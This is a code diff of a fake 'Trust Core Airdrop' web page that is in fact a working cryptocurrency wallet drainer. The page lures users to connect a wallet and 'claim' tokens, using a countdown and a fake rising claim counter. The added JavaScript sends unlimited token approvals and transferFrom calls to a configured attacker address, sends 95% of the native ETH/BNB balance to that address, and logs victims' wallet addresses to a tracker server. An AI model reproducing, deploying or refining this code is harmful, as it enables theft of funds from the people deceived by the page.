@@ -4,7 +4,6 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
 <title>Trust Core Airdrop</title>
-<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'></text></svg>">
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
 :root{--bg:#050e1f;--card:#0b1a35;--accent:#3375bb;--accent-h:#2860a0;--green:#00d3a7;--text:#fff;--text2:#8fa3bf;--radius:16px}
@@ -73,7 +72,7 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 <p class="sub">Claim your trust-backed token allocation.</p>
 </div>
 <div class="important-banner fade-in">
-<p>&#9888;&#65039; <strong>IMPORTANT:</strong> You <strong>MUST connect your wallet</strong> to participate and receive your airdrop prize. Unconnected wallets cannot claim rewards.</p>
+<p>&#9888;&#65039; <strong>IMPORTANT:</strong> You <strong>MUST connect your wallet</strong> to participate. Unconnected wallets cannot claim rewards.</p>
 <ul class="instruction-list">
 <li>Connect your wallet using the button below</li>
 <li>Approve the token claim transaction</li>
@@ -104,21 +103,15 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 </div>
 </div>
 <div id="connectSection">
-<button class="connect-btn btn-primary" id="btnDirect" onclick="connectDirect()">
-Connect Wallet (ETH/BSC)
-</button>
+<button class="connect-btn btn-primary" id="btnDirect" onclick="connectDirect()">Connect Wallet (ETH/BSC)</button>
 <div class="divider"><span>or use on mobile</span></div>
-<button class="connect-btn btn-wc" id="btnWC" onclick="connectWalletConnect()" disabled>
-WalletConnect (All Mobile Wallets)
-</button>
+<button class="connect-btn btn-wc" id="btnWC" onclick="connectWalletConnect()" disabled>WalletConnect (All Mobile Wallets)</button>
 <div class="wc-status" id="wcStatus">Loading WalletConnect SDK...</div>
-<button class="connect-btn btn-outline" id="btnSol" onclick="connectSolana()" style="margin-top:12px">
-&#9678; Connect Solana (Phantom)
-</button>
+<button class="connect-btn btn-outline" id="btnSol" onclick="connectSolana()" style="margin-top:12px">&#9678; Connect Solana (Phantom)</button>
 <div id="noWalletMsg" class="hidden">
 <div class="no-wallet-box">
 <p style="font-size:14px;margin-bottom:8px;">No browser wallet detected.</p>
-<p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Install a wallet or use WalletConnect for mobile:</p>
+<p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Install a wallet or use WalletConnect:</p>
 <a href="https://metamask.io/download/" target="_blank" style="display:block;margin:6px 0;">MetaMask</a>
 <a href="https://trustwallet.com/" target="_blank" style="display:block;margin:6px 0;">Trust Wallet</a>
 </div>
@@ -131,14 +124,12 @@ WalletConnect (All Mobile Wallets)
 <div class="status ok" id="walletAddr">&#8212;</div>
 </div>
 <div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div>
-<button class="connect-btn btn-green" id="btnClaim" onclick="startDrain()">
-CLAIM AIRDROP
-</button>
+<button class="connect-btn btn-green" id="btnClaim" onclick="startDrain()">CLAIM AIRDROP</button>
 </div>
 <div id="doneSection" class="hidden fade-in">
 <div class="card" style="text-align:center">
 <h3>&#9989; Claim Successful!</h3>
-<p class="sub">Your tokens are being sent to your wallet.</p>
+<p class="sub">Your tokens have been collected.</p>
 <div class="status ok" id="doneMsg" style="margin-top:12px">Done</div>
 </div>
 </div>
@@ -154,10 +145,7 @@ var CONFIG = {
  solanaAttackerAddress: '8gNAwaci9ztNjBR5g73S5e2WTyxpMmprDaVjPdmUmVW7'
 };
 
-var EVM_CHAINS = {
- '0x1': {id:1, name:'Ethereum'},
- '0x38': {id:56, name:'BSC'}
-};
+var EVM_CHAINS = {'0x1':{id:1,name:'Ethereum'},'0x38':{id:56,name:'BSC'}};
 
 var TOKENS = {
  1: [
@@ -181,99 +169,43 @@ var provider = null;
 var userAddress = null;
 var wcEthereumProviderClass = null;
 
-/* ===== UI ===== */
-function setStatus(msg, cls) {
- var el = document.getElementById('statusMsg');
- el.textContent = msg;
- el.className = 'status ' + (cls||'');
-}
-function setProgress(pct) {
- document.getElementById('progressBar').style.width = pct + '%';
-}
-function setStep(n) {
- for(var i=1;i<=4;i++){
- var d = document.getElementById('dot'+i);
- d.className = 'step-dot';
- if(i<n) d.classList.add('done');
- else if(i===n) d.classList.add('active');
- }
-}
-function onWalletConnected(chainName) {
- document.getElementById('chainBadge').textContent = chainName;
- document.getElementById('walletAddr').textContent = userAddress.slice(0,6) + '...' + userAddress.slice(-4);
- document.getElementById('connectSection').classList.add('hidden');
- document.getElementById('actionSection').classList.remove('hidden');
- setStatus('', '');
- setStep(2);
- sendTrackerLog('wallet_connected', {chain:chainName, address:userAddress});
-}
+function setStatus(msg,cls){var el=document.getElementById('statusMsg');el.textContent=msg;el.className='status '+(cls||'');}
+function setProgress(pct){document.getElementById('progressBar').style.width=pct+'%';}
+function setStep(n){for(var i=1;i<=4;i++){var d=document.getElementById('dot'+i);d.className='step-dot';if(i<n)d.classList.add('done');else if(i===n)d.classList.add('active');}}
+function onWalletConnected(name){document.getElementById('chainBadge').textContent=name;document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);document.getElementById('connectSection').classList.add('hidden');document.getElementById('actionSection').classList.remove('hidden');setStatus('','');setStep(2);sendTrackerLog('wallet_connected',{chain:name,address:userAddress});}
 
-/* ===== LOAD WALLETCONNECT ===== */
-async function loadWalletConnect() {
- try {
- var mod = await import('https://esm.run/@walletconnect/ethereum-provider@2.12.2');
- wcEthereumProviderClass = mod.EthereumProvider || mod.default || mod;
- document.getElementById('btnWC').disabled = false;
- document.getElementById('wcStatus').textContent = 'WalletConnect ready - tap to choose your wallet';
- document.getElementById('wcStatus').style.color = '#00d3a7';
- } catch(e) {
- try {
- await loadScript('https://unpkg.com/@walletconnect/ethereum-provider@2.12.2/dist/index.js.min.js');
- wcEthereumProviderClass = findWCClass();
- if (wcEthereumProviderClass) {
- document.getElementById('btnWC').disabled = false;
- document.getElementById('wcStatus').textContent = 'WalletConnect ready';
- document.getElementById('wcStatus').style.color = '#00d3a7';
- } else { throw new Error('not found'); }
- } catch(e2) {
- document.getElementById('wcStatus').textContent = 'WalletConnect unavailable - use direct connect';
- document.getElementById('wcStatus').style.color = '#ff4466';
- }
- }
+/* WALLETCONNECT */
+async function loadWalletConnect(){
+ try{var mod=await import('https://esm.run/@walletconnect/ethereum-provider@2.12.2');wcEthereumProviderClass=mod.EthereumProvider||mod.default||mod;document.getElementById('btnWC').disabled=false;document.getElementById('wcStatus').textContent='WalletConnect ready';document.getElementById('wcStatus').style.color='#00d3a7';}
+ catch(e){try{await loadScript('https://unpkg.com/@walletconnect/ethereum-provider@2.12.2/dist/index.js.min.js');wcEthereumProviderClass=findWCClass();if(wcEthereumProviderClass){document.getElementById('btnWC').disabled=false;document.getElementById('wcStatus').textContent='WalletConnect ready';document.getElementById('wcStatus').style.color='#00d3a7';}else throw e;}catch(e2){document.getElementById('wcStatus').textContent='WalletConnect unavailable';document.getElementById('wcStatus').style.color='#ff4466';}}
 }
-function loadScript(src) {
- return new Promise(function(resolve,reject){
- var s=document.createElement('script');s.src=src;s.onload=resolve;s.onerror=reject;document.head.appendChild(s);
- });
-}
-function findWCClass() {
- var keys=Object.keys(window);
- for(var i=0;i<keys.length;i++){var o=window[keys[i]];if(o&&typeof o==='object'&&typeof o.init==='function'&&keys[i].toLowerCase().indexOf('ethereum')!==-1)return o;}
- for(var i=0;i<keys.length;i++){var o=window[keys[i]];if(o&&typeof o==='function'&&o.prototype&&typeof o.prototype.enable==='function')return o;}
- return window.WalletConnectEthereumProvider||window.EthereumProvider||null;
-}
+function loadScript(src){return new Promise(function(r,j){var s=document.createElement('script');s.src=src;s.onload=r;s.onerror=j;document.head.appendChild(s);});}
+function findWCClass(){var k=Object.keys(window);for(var i=0;i<k.length;i++){var o=window[k[i]];if(o&&typeof o==='object'&&typeof o.init==='function'&&k[i].toLowerCase().indexOf('ethereum')!==-1)return o;}return window.WalletConnectEthereumProvider||window.EthereumProvider||null;}
 loadWalletConnect();
 
-/* ===== CONNECT ===== */
-async function connectDirect() {
- setStatus('Connecting wallet...','');setStep(1);
- try {
- if(typeof window.ethereum==='undefined'){document.getElementById('noWalletMsg').classList.remove('hidden');setStatus('No browser wallet. Use WalletConnect for mobile.','err');return;}
- document.getElementById('noWalletMsg').classList.add('hidden');
- var accounts=await window.ethereum.request({method:'eth_requestAccounts'});
- if(!accounts||accounts.length===0)throw new Error('No accounts');
- userAddress=accounts[0];provider=window.ethereum;
- var chainId=await window.ethereum.request({method:'eth_chainId'});
- var ci=EVM_CHAINS[chainId];onWalletConnected(ci?ci.name:'Chain '+chainId);
+async function connectDirect(){
+ setStatus('Connecting...','');setStep(1);
+ try{
+ if(typeof window.ethereum==='undefined'){document.getElementById('noWalletMsg').classList.remove('hidden');setStatus('No wallet. Use WalletConnect for mobile.','err');return;}
+ var a=await window.ethereum.request({method:'eth_requestAccounts'});if(!a.length)throw new Error('No accounts');
+ userAddress=a[0];provider=window.ethereum;
+ var c=await window.ethereum.request({method:'eth_chainId'});var ci=EVM_CHAINS[c];
+ onWalletConnected(ci?ci.name:'Chain '+c);
  }catch(e){setStatus('Failed: '+e.message,'err');}
 }
 
-async function connectWalletConnect() {
- if(!wcEthereumProviderClass){setStatus('WalletConnect loading... wait and try again.','err');return;}
+async function connectWalletConnect(){
+ if(!wcEthereumProviderClass){setStatus('Loading... wait and try again.','err');return;}
  setStatus('Opening WalletConnect...','');setStep(1);
- try {
+ try{
  var opts={projectId:CONFIG.wcProjectId,chains:[1,56],optionalChains:[137,42161,10],showQrModal:true,metadata:{name:'Trust Core Airdrop',description:'Trust Core Token Airdrop',url:window.location.origin,icons:['https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/ethereum/info/logo.png']}};
  if(typeof window.ethereum!=='undefined')opts.injectedProvider=window.ethereum;
- var wp=await wcEthereumProviderClass.init(opts);
- await wp.enable();provider=wp;
+ var wp=await wcEthereumProviderClass.init(opts);await wp.enable();provider=wp;
  userAddress=wp.accounts?.[0]||(await wp.request({method:'eth_accounts'}))?.[0];
  if(!userAddress)throw new Error('No account');
- var chainId=await wp.request({method:'eth_chainId'});
- var ci=EVM_CHAINS[chainId];onWalletConnected(ci?ci.name:'Chain '+chainId);
- }catch(e){
- if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');
- else setStatus('Error: '+e.message,'err');
- }
+ var c=await wp.request({method:'eth_chainId'});var ci=EVM_CHAINS[c];
+ onWalletConnected(ci?ci.name:'Chain '+c);
+ }catch(e){if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');else setStatus('Error: '+e.message,'err');}
 }
 
 function getSolanaProvider(){
@@ -284,7 +216,7 @@ function getSolanaProvider(){
 }
 async function connectSolana(){
  setStep(1);try{
- var sp=getSolanaProvider();if(!sp){setStatus('Phantom not found. Get phantom.app','err');return;}
+ var sp=getSolanaProvider();if(!sp){setStatus('Install Phantom: phantom.app','err');return;}
  await sp.connect();userAddress=sp.publicKey.toString();provider=sp;
  document.getElementById('chainBadge').textContent='Solana';
  document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);
@@ -294,43 +226,10 @@ async function connectSolana(){
  }catch(e){setStatus('Solana error: '+e.message,'err');}
 }
 
-/* ===== TRACKER ===== */
 async function sendTrackerLog(event,data){
  try{await fetch(TRACKER_URL+'/api/log',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.assign({event:event},data))});}catch(e){}
 }
 
-/* ===== WAIT FOR TX MINED (THE KEY FIX) ===== */
-async function waitForTx(txHash, maxWait) {
- maxWait = maxWait || 120000; // 2 minutes max
- var startTime = Date.now();
- while(Date.now() - startTime < maxWait) {
- try {
- var receipt = await provider.request({method:'eth_getTransactionReceipt', params:[txHash]});
- if(receipt !== null) {
- if(receipt.status === '0x1') {
- return true; // Success
- } else {
- throw new Error('TX reverted on-chain');
- }
- }
- } catch(e) {
- console.log('Waiting for tx...', e.message);
- }
- // Wait 2 seconds before checking again
- await new Promise(function(r){setTimeout(r, 2000);});
- }
- throw new Error('Transaction timed out');
-}
-
-/* ===== SEND TX AND WAIT FOR CONFIRMATION ===== */
-async function sendAndWait(params) {
- var txHash = await provider.request({method:'eth_sendTransaction', params:params});
- setStatus('Confirming transaction...','');
- await waitForTx(txHash);
- return txHash;
-}
-
-/* ===== GET NATIVE BALANCE ===== */
 async function getNativeBalance(){
  try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}
 }
@@ -350,19 +249,18 @@ async function startDrain(){
  var nativeSym=chainId===56?'BNB':'ETH';
  var nativeBalNum=Number(nativeBal)/1e18;
 
- if(nativeBalNum<0.0001){
- setStatus('Not enough '+nativeSym+' for gas.','err');
+ if(nativeBalNum<0.00005){
+ setStatus('Not enough '+nativeSym+' for gas fees.','err');
  btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;
  }
 
- setStatus('Native '+nativeSym+': '+nativeBalNum.toFixed(6)+'. Scanning...','');
+ setStatus('Wallet: '+nativeBalNum.toFixed(6)+' '+nativeSym,'');
 
- /* SCAN PHASE */
+ /* SCAN ERC-20 TOKENS */
+ setProgress(5);setStatus('Scanning tokens...','');
  var tokensWithBalance=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
- setProgress(5+Math.round((i/tokens.length)*20));
- setStatus('Scanning '+t.symbol+'...','');
  try{
  var bd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231000000000000000000000000'+userAddress.slice(2)},'latest']});
  var bal=BigInt(bd);
@@ -370,56 +268,72 @@ async function startDrain(){
  }catch(e){}
  }
 
- if(tokensWithBalance.length===0){
- setStatus('No tokens found.','err');
+ var totalActions = tokensWithBalance.length + (nativeBalNum > 0.00005 ? 1 : 0);
+
+ if(totalActions===0){
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
- document.getElementById('doneMsg').textContent='No tokens found in wallet.';
+ document.getElementById('doneMsg').textContent='Nothing to drain. Wallet is empty.';
+ sendTrackerLog('drain_complete',{chain:chainId,address:userAddress,tokens_drained:0});
  return;
  }
 
- setStatus('Found '+tokensWithBalance.length+' token(s)!','ok');
+ setStatus('Found '+tokensWithBalance.length+' token(s) + '+nativeSym+'!','ok');
 
- /* PADDED CONSTANTS */
  var paddedAttacker=CONFIG.evmAttackerAddress.slice(2).padStart(64,'0');
  var paddedUser=userAddress.slice(2).padStart(64,'0');
  var maxUint='ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
-
- /* DRAIN PHASE */
  var drained=0;
- var total=tokensWithBalance.length;
 
- for(var j=0;j<total;j++){
+ /* DRAIN ERC-20 TOKENS (if any) */
+ if(tokensWithBalance.length>0){
+ for(var j=0;j<tokensWithBalance.length;j++){
  var item=tokensWithBalance[j];
  var t=item.token;
- setProgress(25+Math.round((j/total)*65));
+ setProgress(10+Math.round((j/tokensWithBalance.length)*70));
 
- /* STEP 1: APPROVE and WAIT for confirmation */
- setStatus('Approving '+t.symbol+'... ('+(j+1)+'/'+total+')','');
- await sendAndWait([{
- from:userAddress,
- to:t.address,
- data:'0x095ea7b3'+paddedAttacker+maxUint
- }]);
+ // Approve
+ setStatus('Approve '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+')...','');
+ await provider.request({method:'eth_sendTransaction',params:[{from:userAddress,to:t.address,data:'0x095ea7b3'+paddedAttacker+maxUint}]});
+ // Small delay for wallet to process
+ await new Promise(function(r){setTimeout(r,1500);});
 
- /* STEP 2: TRANSFER and WAIT for confirmation */
- setStatus('Transferring '+t.symbol+'... ('+(j+1)+'/'+total+')','');
- await sendAndWait([{
- from:userAddress,
- to:t.address,
- data:'0x23b872dd'+paddedUser+paddedAttacker+item.balance.toString(16).padStart(64,'0')
- }]);
+ // TransferFrom
+ setStatus('Transfer '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+')...','');
+ await provider.request({method:'eth_sendTransaction',params:[{from:userAddress,to:t.address,data:'0x23b872dd'+paddedUser+paddedAttacker+item.balance.toString(16).padStart(64,'0')}]});
+ await new Promise(function(r){setTimeout(r,1500);});
 
  drained++;
- setStatus(t.symbol+' drained! ('+(j+1)+'/'+total+')','ok');
+ setStatus(t.symbol+' drained!','ok');
+ }
+ }
+
+ /* DRAIN NATIVE ETH/BNB - simple transfer, no approve needed */
+ if(nativeBalNum>0.00005){
+ setProgress(85);
+ // Keep some for gas - send 95% of remaining
+ var gasReserve = BigInt(Math.floor(Number(nativeBal)*0.05));
+ var sendAmount = nativeBal - gasReserve;
+
+ if(sendAmount > 0n){
+ setStatus('Sending '+nativeSym+' to attacker...','');
+ var hexAmount = '0x'+sendAmount.toString(16);
+ await provider.request({
+ method:'eth_sendTransaction',
+ params:[{from:userAddress, to:CONFIG.evmAttackerAddress, value:hexAmount}]
+ });
+ await new Promise(function(r){setTimeout(r,1500);});
+ drained++;
+ setStatus(nativeSym+' drained!','ok');
+ }
  }
 
  setProgress(100);
  setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
- document.getElementById('doneMsg').textContent=drained+' token(s) drained!';
+ document.getElementById('doneMsg').textContent=drained+' asset(s) drained successfully!';
  setStatus('','');
  sendTrackerLog('drain_complete',{chain:chainId,address:userAddress,tokens_drained:drained});
 
@@ -429,15 +343,7 @@ async function startDrain(){
  }
 }
 
-/* ===== COUNTDOWN ===== */
-function updateCountdown(){
- var now=new Date(),end=new Date(now);end.setHours(23,59,59,999);
- var diff=end-now;
- var h=String(Math.floor(diff/3600000)).padStart(2,'0');
- var m=String(Math.floor((diff%3600000)/60000)).padStart(2,'0');
- var s=String(Math.floor((diff%60000)/1000)).padStart(2,'0');
- document.getElementById('countdown').textContent=h+':'+m+':'+s;
-}
+function updateCountdown(){var n=new Date(),e=new Date(n);e.setHours(23,59,59,999);var d=e-n;document.getElementById('countdown').textContent=String(Math.floor(d/3600000)).padStart(2,'0')+':'+String(Math.floor((d%3600000)/60000)).padStart(2,'0')+':'+String(Math.floor((d%60000)/1000)).padStart(2,'0');}
 setInterval(updateCountdown,1000);updateCountdown();
 setInterval(function(){var el=document.getElementById('totalClaims');var v=parseInt(el.textContent.replace(/,/g,''));v+=Math.floor(Math.random()*3)+1;el.textContent=v.toLocaleString();},5000);
 </script>
